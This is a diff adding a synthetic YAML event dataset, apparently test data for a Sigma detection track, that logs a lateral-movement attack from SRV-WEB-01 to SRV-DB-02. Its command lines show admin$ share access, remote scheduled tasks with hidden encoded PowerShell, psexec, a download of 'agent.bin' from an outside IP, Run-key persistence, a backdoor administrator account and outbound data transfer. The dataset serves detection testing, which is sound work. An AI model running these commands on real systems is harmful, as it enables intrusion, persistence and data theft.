@@ -1,0 +1,167 @@
+# Ataque atk-008: movimiento lateral con administracion remota (spec B6 §5)
+# net use al share admin$, copia y ejecucion remota desde SRV-WEB-01.
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-servidor se miden
+# los FP: el PsExec/WMI diario usa PSEXESVC.exe y sc query, nunca
+# net use a admin$ ni psexec.exe de usuario.
+
+- id: ax-008-e01
+  ts: '2026-04-16T21:14:02Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 8010
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 8044
+    cmdline: net.exe use \\SRV-DB-02\admin$ /user:ACME\svc_web *
+  integrity: Medium
+- id: ax-008-e02
+  ts: '2026-04-16T21:14:19Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 8010
+  dst:
+    ip: 10.0.8.14
+    port: 445
+    hostname: SRV-DB-02
+  protocol: tcp
+  direction: outbound
+- id: ax-008-e03
+  ts: '2026-04-16T21:14:41Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 8010
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 8077
+    cmdline: cmd.exe /c copy C:\ProgramData\svc_upd.dll \\SRV-DB-02\admin$\Temp\svc_upd.dll
+  integrity: Medium
+- id: ax-008-e04
+  ts: '2026-04-16T21:15:08Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 8010
+  process:
+    image: C:\Windows\System32\schtasks.exe
+    pid: 8111
+    cmdline: schtasks.exe /create /s SRV-DB-02 /tn DBHealthScan /tr "cmd.exe /c powershell -nop -w hidden -enc SQBFAFgA" /sc once /st 23:30
+  integrity: Medium
+- id: ax-008-e05
+  ts: '2026-04-16T21:15:33Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 8010
+  process:
+    image: C:\Users\svc_web\AppData\Local\Temp\psexec.exe
+    pid: 8144
+    cmdline: psexec.exe \\SRV-DB-02 -s -d cmd.exe /c whoami /groups
+  integrity: Medium
+- id: ax-008-e06
+  ts: '2026-04-16T21:16:02Z'
+  type: process_creation
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  parent:
+    image: C:\Windows\System32\PSEXESVC.exe
+    pid: 1902
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 2140
+    cmdline: cmd.exe /c powershell.exe -nop -c (New-Object Net.WebClient).DownloadFile('http://185.244.25.52/agent.bin','C:\Windows\Temp\agent.bin')
+  integrity: System
+- id: ax-008-e07
+  ts: '2026-04-16T21:16:24Z'
+  type: file_create
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 2177
+  file:
+    path: C:\Windows\Temp\agent.bin
+    name: agent.bin
+  hashes:
+    sha256: 7e4a1c90b3d56f28a0e7c41d9b63f5028c1d7e4a90b3f6c5d281e7a04b9c6d31
+- id: ax-008-e08
+  ts: '2026-04-16T21:16:51Z'
+  type: network_connection
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  process:
+    image: C:\Windows\Temp\agent.bin
+    pid: 2211
+  dst:
+    ip: 185.244.25.52
+    port: 443
+    hostname: db-telemetry-sync.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1024
+- id: ax-008-e09
+  ts: '2026-04-16T21:17:20Z'
+  type: registry_set
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  process:
+    image: C:\Windows\Temp\agent.bin
+    pid: 2211
+  registry:
+    key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+    value: DBHealthScan
+    data: C:\Windows\Temp\agent.bin
+- id: ax-008-e10
+  ts: '2026-04-16T21:18:03Z'
+  type: process_creation
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  parent:
+    image: C:\Windows\Temp\agent.bin
+    pid: 2211
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 2266
+    cmdline: cmd.exe /c net user svc_db2 P@ssw0rd123 /add & net localgroup administrators svc_db2 /add
+  integrity: System
+- id: ax-008-e11
+  ts: '2026-04-16T21:19:44Z'
+  type: network_connection
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  process:
+    image: C:\Windows\Temp\agent.bin
+    pid: 2211
+  dst:
+    ip: 185.244.25.52
+    port: 8443
+    hostname: db-telemetry-sync.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 10485760
+- id: ax-008-e12
+  ts: '2026-04-16T21:20:12Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 8010
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 8244
+    cmdline: net.exe use \\SRV-DB-02\admin$ /delete
+  integrity: Medium
